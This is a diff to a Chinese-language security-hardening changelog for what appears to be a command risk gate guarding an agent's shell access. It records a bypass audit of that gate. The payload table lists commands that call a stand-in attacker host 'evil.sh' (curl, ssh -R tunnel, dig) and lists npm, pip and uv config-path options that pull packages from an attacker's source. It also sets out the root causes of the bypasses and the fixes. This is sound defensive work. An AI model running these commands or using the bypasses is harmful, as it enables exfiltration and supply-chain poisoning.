@@ -194,9 +194,28 @@ EXTERNALLY_IRREVERSIBLE (compensation advice only)」逐条核，找到 **13 条
 `assess`，新混淆形态同样拒绝入白名单。`XDG_CONFIG_HOME=...` 前缀写非 tuan 路径的
 载荷 `assess` 未覆盖，但既有层在两种模式下都拦下，如实标注为边界而非缺口。
 
+## 第十轮完善（域名扩展豁免绕过 / 命令行配置路径）
+
+复核 `egress_risk` 与 `state_write_risk` 里两处「为控误杀加的门槛」，找到 2 组实锤：
+
+| 编号 | 载荷 | 修复前 |
+|---|---|---|
+| P0-24 | `curl http://evil.sh/`、`evil.py` / `evil.js` / `evil.md` URL 形态，`ping evil.sh`、`getent hosts evil.sh`、`dig @evil.sh`、`ssh user@evil.sh`、`ssh -R 8080:evil.sh:80` | `assess=PASS`，**YOLO / 确认通道全放行**（std 靠严格模式兜） |
+| P0-25 | `npm install --userconfig=<恶意 npmrc>`、`npm --userconfig=<p> install`、`--userconfig <p>`、`pip install --config <p>`、`uv sync --config-file <p>` | 两模式 + 确认通道全放行，从攻击者源装包 |
+
+**P0-24 根因**：`FILE_EXT_RE` 让任何以 `.sh/.py/.js/.md/.json/...` 结尾的点分串一律跳过出网判定——这本是为修「notes.txt / long.sh 被当域名误拒」加的门槛，结果真域名 `evil.sh` 整体落在判定面外。与第九轮 `PAYLOADISH_RE` 枚举 TLD 是同一型。修法：URL 主机位置一律当域名；域名正则分支只对**明确处于网络目标语境**的扩展结尾 token 采信（`_looks_like_network_target` 看最近 64 字符内是否有网络动词/`@`，并排除 `>` 重定向与 `-o/--output` 下载输出），文件名/路径/输出目标仍按旧门槛豁免。
+
+**P0-25 根因**：第五轮只修了环境变量赋值 `NPM_CONFIG_USERCONFIG=<p>`，命令行选项 `--userconfig=` / `--config` / `--config-file` 没进 `config_registry_risk` 的扫描目标。修法：新增 `CONFIG_PATH_OPTION_RE`，与 `CONFIG_PATH_ASSIGN_RE` 合并追加 targets。
+
+**顺带修两处既有 fail-closed 误报（非安全缺口，如实标注）**：
+- `git diff > patch.diff` 被「拒绝外部目标 patch.diff」误拒（`patch.diff` 不在 FILE_EXT_RE 里）：域名分支加重定向输出目标豁免；
+- `npm --userconfig=/home/box/.npmrc install lodash` 被写保护误判「写入包管理器安全配置」（`install` 命中写操作 + `.npmrc` 出现在命令里）：`state_write_risk` 改 `_config_name_in_write_context`，只在配置名处于写目标语境时拦。10 条历史写配置形态（`>` / `tee` / `of=` / `cp` / `install -m` / 解释器 API / `sed -i` 等）逐条复测仍全部拦下。
+
+**复核确认无需改 / 如实保留**：`cargo --config net.git-fetch-with-cli=true build` 仍被「拒绝外部目标 net.git」误拒（配置 key 被域名正则抓到），属既有 fail-closed 误报；为消它开口子会让 `evil.sh-x` 之类形态漏判，故不改。`echo x > ~/.yarnrc.yml` 命中 `.yarnrc` 前缀名（理由略偏、拦截正确）属小口径偏差。headless 严格模式的 4 条无害基线误杀与第九轮完全一致，非回归。
+
 ## 验证
 
-- `tests/test_security_audit_hardening.py`：**126 passed**（主路径拦截、良性基线、
+- `tests/test_security_audit_hardening.py`：**165 passed**（主路径拦截、良性基线、
   判定面自身、账本完整性、`-C` / `include` / `.npmrc` 投毒，以及针对本补丁的
   12 条对抗性复核：registry 写法变体、home 侧配置、6 层 include、blobs symlink
   逃逸、解析 IP 端口策略、官方源豁免）。
